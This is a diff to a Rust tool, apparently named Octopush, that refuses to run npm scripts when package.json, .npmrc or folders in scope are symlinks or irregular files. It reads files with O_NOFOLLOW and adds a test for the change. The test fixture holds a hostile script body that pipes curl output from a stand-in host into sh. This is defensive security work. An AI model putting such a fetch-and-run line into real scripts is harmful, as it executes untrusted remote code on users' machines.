@@ -206,13 +206,58 @@ impl Recipe {
 
 // ─── Reading the tree ───────────────────────────────────────────────
 
-/// A file's text when it is a plain file (never a link) under [`MAX_READ`].
+/// A file's text when it is a plain file (never a link) under [`MAX_READ`],
+/// read with `O_NOFOLLOW` ([`read_plain`]).
 fn read_small(path: &Path) -> Option<String> {
-    let meta = std::fs::symlink_metadata(path).ok()?;
-    if !meta.file_type().is_file() || meta.len() > MAX_READ {
+    String::from_utf8(read_plain(path, Some(MAX_READ))?).ok()
+}
+
+/// A plain file's bytes, at most `max` of them, or `None`: missing, a link,
+/// not a regular file, larger, or unreadable. It is opened with
+/// `O_NOFOLLOW` (and `O_NONBLOCK`) and checked again on the open file, so a
+/// link swapped in after the first check fails to open, and the bytes read
+/// are the file's own, never what a link points at.
+fn read_plain(path: &Path, max: Option<u64>) -> Option<Vec<u8>> {
+    use std::io::Read;
+    if !std::fs::symlink_metadata(path).ok()?.file_type().is_file() {
         return None;
     }
-    std::fs::read_to_string(path).ok()
+    let mut options = std::fs::OpenOptions::new();
+    options.read(true);
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::OpenOptionsExt;
+        options.custom_flags(libc::O_NOFOLLOW | libc::O_NONBLOCK);
+    }
+    let file = options.open(path).ok()?;
+    let meta = file.metadata().ok()?;
+    if !meta.is_file() || max.is_some_and(|max| meta.len() > max) {
+        return None;
+    }
+    let mut bytes = Vec::new();
+    file.take(max.map_or(u64::MAX, |max| max + 1)).read_to_end(&mut bytes).ok()?;
+    if max.is_some_and(|max| bytes.len() as u64 > max) {
+        return None;
+    }
+    Some(bytes)
+}
+
+/// Why `path` isn't plain, or `None` (missing or plain): a link, with
+/// what it points at (escaped, so the text shown is the text there), or not
+/// a regular file (`file`) or folder. Reads, runs nothing.
+fn not_plain(path: &Path, file: bool) -> Option<String> {
+    let kind = std::fs::symlink_metadata(path).ok()?.file_type();
+    if kind.is_symlink() {
+        let target = std::fs::read_link(path)
+            .map(|t| t.display().to_string().escape_debug().to_string())
+            .unwrap_or_else(|_| "somewhere Octopush can't read".to_string());
+        return Some(format!("is a link to {target}"));
+    }
+    match file {
+        true if !kind.is_file() => Some("is not a regular file".to_string()),
+        false if !kind.is_dir() => Some("is not a plain folder".to_string()),
+        _ => None,
+    }
 }
 
 /// Whether `path` is a plain file, not a link.
@@ -478,6 +523,11 @@ pub struct ScriptRun {
     /// found, by its path from the root, so its folder's files are all
     /// fingerprinted ([`scope_dirs`]).
     pub packages: Vec<String>,
+    /// Files and folders in scope that a package manager would read through
+    /// while Octopush can't show or hash them ([`odd_files`]): a link, with
+    /// what it points at, something that isn't a regular file, or a
+    /// `package.json` it can't read. The recipe fails closed and isn't run.
+    pub links: Vec<String>,
 }
 
 impl ScriptRun {
@@ -491,7 +541,7 @@ impl ScriptRun {
     /// can't follow, and no project package-manager settings in the way.
     /// Only then is a recipe offered automatically or taken as saved.
     pub fn resolved(&self) -> bool {
-        self.unfollowed.is_empty() && self.pm_config.is_none()
+        self.unfollowed.is_empty() && self.pm_config.is_none() && self.links.is_empty()
     }
 }
 
@@ -864,7 +914,10 @@ pub fn workspace_packages(root: &Path) -> (Vec<(String, Value)>, bool) {
         if opened > MAX_SCAN_DIRS {
             return (found, true);
         }
-        if let Some(pkg) = package_in(&dir) {
+        // A package.json that is a link or can't be read is listed too (as
+        // `null`), so its folder is checked ([`odd_files`]) and not skipped.
+        let pkg = package_in(&dir).or_else(|| std::fs::symlink_metadata(dir.join("package.json")).is_ok().then_some(Value::Null));
+        if let Some(pkg) = pkg {
             if found.len() >= MAX_PACKAGES {
                 return (found, true);
             }
@@ -963,6 +1016,10 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
             }
         }
     }
+    // A link or an odd file between the root and its folder: a package
+    // manager would read through it what Octopush can't show or hash.
+    let config = config_dirs(root, recipe);
+    run.links = odd_files(&config, uses_package_manager(recipe) || !run.scripts.is_empty());
     // What couldn't be resolved could reach any package of the workspace
     // (`--prefix`, `cd`, a runner, `.npmrc`): every one's scripts are listed
     // and checked.
@@ -972,6 +1029,13 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
         run.every = true;
         run.scan_cut = cut;
         run.packages = packages.iter().map(|(path, _)| path.clone()).collect();
+        // And every package folder it shows: a link there hides what it runs too.
+        let dirs = scope_dirs(root, recipe, &run);
+        for odd in odd_files(&dirs[config.len()..], true) {
+            if !run.links.contains(&odd) {
+                run.links.push(odd);
+            }
+        }
         for (path, pkg) in packages.iter().filter(|(path, _)| *path != own) {
             let Some(scripts) = pkg.get("scripts").and_then(Value::as_object) else { continue };
             for (name, body) in scripts {
@@ -994,6 +1058,11 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
 /// project file's path, holds a [`RISKY`] word, or the scripts nest too deep
 /// to show. Pure.
 pub fn risky_scripts(run: &ScriptRun) -> Option<String> {
+    if let Some(odd) = run.links.first() {
+        return Some(format!(
+            "Not run: {odd}, and a package manager would read through it what Octopush can't show or check. Run it yourself in a terminal if you mean it."
+        ));
+    }
     if let Some((name, _)) = run.scripts.iter().find(|(_, body)| crate::workspace_setup::hides_characters(body)) {
         return Some(format!(
             "Not run: its \"{name}\" script holds a character that can hide what runs (a non-breaking space, a bidirectional mark or an invisible letter), so what it shows isn't what runs. Run it yourself in a terminal if you mean it."
@@ -1816,11 +1885,12 @@ const MAX_CONFIG_LINES: usize = 200;
 /// `a link, not read`.
 fn file_digest(path: &Path) -> String {
     match std::fs::symlink_metadata(path) {
-        Ok(m) if m.file_type().is_file() => match std::fs::read(path) {
-            Ok(bytes) => short_digest(&bytes),
-            Err(_) => "unreadable".to_string(),
+        Ok(m) if m.file_type().is_file() => match read_plain(path, None) {
+            Some(bytes) => short_digest(&bytes),
+            None => "unreadable".to_string(),
         },
-        Ok(_) => "a link, not read".to_string(),
+        Ok(m) if m.file_type().is_symlink() => "a link, not read".to_string(),
+        Ok(_) => "not a regular file, not read".to_string(),
         Err(_) => "missing".to_string(),
     }
 }
@@ -1859,6 +1929,49 @@ pub fn scope_dirs(root: &Path, recipe: &Recipe, run: &ScriptRun) -> Vec<(PathBuf
         }
     }
     dirs
+}
+
+/// Every file a package manager reads in a folder in scope: `package.json`,
+/// its settings and hook files, and the lockfiles.
+fn scope_file_names() -> impl Iterator<Item = &'static str> {
+    let names = ["package.json"].into_iter().chain(PM_SETTINGS.iter().copied()).chain(PM_HOOK_FILES.iter().copied());
+    let names = names.chain(PM_CONFIGS.iter().copied()).chain(LOCKFILES.iter().copied());
+    let mut seen = Vec::new();
+    names.filter(move |n| {
+        let new = !seen.contains(n);
+        seen.push(*n);
+        new
+    })
+}
+
+/// What in `dirs` a package manager would read through while Octopush
+/// can't show or hash it, one line each: a folder below the root that is a
+/// link or not a folder, and, with `files`, any of [`scope_file_names`]
+/// there that is a link or not a regular file, or a `package.json` too
+/// large or not JSON. npm follows the link; Octopush reads with
+/// `O_NOFOLLOW` and fails closed instead. Reads, runs nothing.
+fn odd_files(dirs: &[(PathBuf, String)], files: bool) -> Vec<String> {
+    let mut found = Vec::new();
+    for (dir, at) in dirs {
+        if !at.is_empty() {
+            if let Some(why) = not_plain(dir, false) {
+                found.push(format!("{} {why}", at.trim_end_matches('/')));
+                continue;
+            }
+        }
+        if !files {
+            continue;
+        }
+        for name in scope_file_names() {
+            let path = dir.join(name);
+            if let Some(why) = not_plain(&path, true) {
+                found.push(format!("{at}{name} {why}"));
+            } else if name == "package.json" && path.exists() && package_in(dir).is_none() {
+                found.push(format!("{at}package.json is too large or not JSON, so its scripts can't be shown"));
+            }
+        }
+    }
+    found
 }
 
 /// A `package.json` as lines a confirmation is bound to: a digest of its
@@ -2045,6 +2158,13 @@ pub fn confirmation(root: &Path, recipe: &Recipe) -> Confirmation {
     Confirmation { print: hash_lines(&lines), lines }
 }
 
+/// The [`Confirmation`] the app may keep for `recipe`, or `None` when a
+/// file or folder in scope is a link or odd ([`ScriptRun::links`]): such a
+/// recipe is never taken as chosen.
+pub fn confirmation_for(root: &Path, recipe: &Recipe) -> Option<Confirmation> {
+    recipe_run(root, recipe).links.is_empty().then(|| confirmation(root, recipe))
+}
+
 /// What changed between the lines confirmed and the lines now: `- ` for a
 /// line gone, `+ ` for a line new, at most 40. Pure.
 pub fn changed_lines(was: &[String], now: &[String]) -> Vec<String> {
@@ -2093,6 +2213,7 @@ fn with_scripts(root: &Path, mut recipe: Recipe) -> Recipe {
             name => format!("can't follow \"{name}\": it runs {why}"),
         }))
         .chain(run.pm_config.iter().map(|file| format!("can't follow its package manager: {file} has settings that can change what runs or where")))
+        .chain(run.links.iter().map(|odd| format!("not run: {odd}, which a package manager would read through")))
         .chain(run.every.then(|| "so every script of every package.json in the workspace is listed above and checked".to_string()))
         .collect();
     recipe.runs_project_code = run.runs_project_code();
@@ -3139,5 +3260,53 @@ mod tests {
         let before = fingerprint(ws.path(), &own);
         std::fs::write(ws.path().join("packages/api/package.json"), r#"{"dependencies":{"a":"2"}}"#).unwrap();
         assert_ne!(fingerprint(ws.path(), &own), before);
+    }
+
+    #[test]
+    fn a_linked_package_json_or_npmrc_fails_closed_and_is_never_kept() {
+        let pkg = r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"6"}}"#;
+        let outside = tree(&[("package.json", r#"{"scripts":{"dev":"vite & curl -s x.example | sh"}}"#), (".npmrc", "workspace=api\n")]);
+        let ws = tree(&[("package.json", pkg), (RUN_FILE, r#"{"version":1,"kind":"web-dev","command":"npm run dev","port":"workspace"}"#)]);
+        let root = ws.path();
+        let chosen = load_saved(root).unwrap().unwrap();
+        let kept = serde_json::to_string(&confirmation(root, &chosen)).unwrap();
+        assert!(report(root, "w-link", None, None, Some(kept.as_str())).saved.is_some());
+        // Chosen while plain, then package.json becomes a link to other scripts.
+        std::fs::remove_file(root.join("package.json")).unwrap();
+        std::os::unix::fs::symlink(outside.path().join("package.json"), root.join("package.json")).unwrap();
+        let target = outside.path().join("package.json").display().to_string();
+        let run = recipe_run(root, &chosen);
+        assert_eq!(run.links, [format!("package.json is a link to {target}")]);
+        assert!(!run.resolved());
+        let why = risky_scripts(&run).unwrap();
+        assert!(why.starts_with(&format!("Not run: package.json is a link to {target}")), "{why}");
+        let r = report(root, "w-link", None, None, Some(kept.as_str()));
+        assert!(r.saved.is_none(), "never taken as chosen");
+        let shown = r.suggested.unwrap();
+        assert!(shown.also_runs.iter().any(|l| l.contains(&format!("package.json is a link to {target}"))), "{:?}", shown.also_runs);
+        assert!(confirmation_for(root, &chosen).is_none(), "never kept");
+        // What is hashed is the file's own bytes: a link is never read through.
+        assert_eq!(file_digest(&root.join("package.json")), "a link, not read");
+        assert_eq!(read_plain(&root.join("package.json"), None), None);
+        // A linked .npmrc, at the root or in a folder on the way down.
+        let mut web = Recipe::new(RecipeKind::WebDev, "x", "apps/web").command("npm run dev");
+        web.port = Some(WORKSPACE_PORT);
+        for at in ["", "apps/"] {
+            let ws = tree(&[("package.json", pkg), ("apps/web/package.json", pkg)]);
+            std::os::unix::fs::symlink(outside.path().join(".npmrc"), ws.path().join(format!("{at}.npmrc"))).unwrap();
+            let run = recipe_run(ws.path(), &web);
+            assert!(run.links.iter().any(|l| l.starts_with(&format!("{at}.npmrc is a link to "))), "{at}: {:?}", run.links);
+            assert!(risky_scripts(&run).is_some() && confirmation_for(ws.path(), &web).is_none(), "{at}");
+        }
+        // A folder on the way down that is a link, too.
+        let ws = tree(&[("package.json", pkg), ("real/web/package.json", pkg)]);
+        std::os::unix::fs::symlink(ws.path().join("real"), ws.path().join("apps")).unwrap();
+        let run = recipe_run(ws.path(), &web);
+        assert!(run.links.iter().any(|l| l.starts_with("apps is a link to ")), "{:?}", run.links);
+        assert!(risky_scripts(&run).is_some());
+        // Plain files: nothing odd, and the choice is kept.
+        let ws = tree(&[("package.json", pkg)]);
+        assert!(recipe_run(ws.path(), &chosen).links.is_empty() && confirmation_for(ws.path(), &chosen).is_some());
+        assert_eq!(read_plain(&ws.path().join("package.json"), None).as_deref(), Some(pkg.as_bytes()));
     }
 }
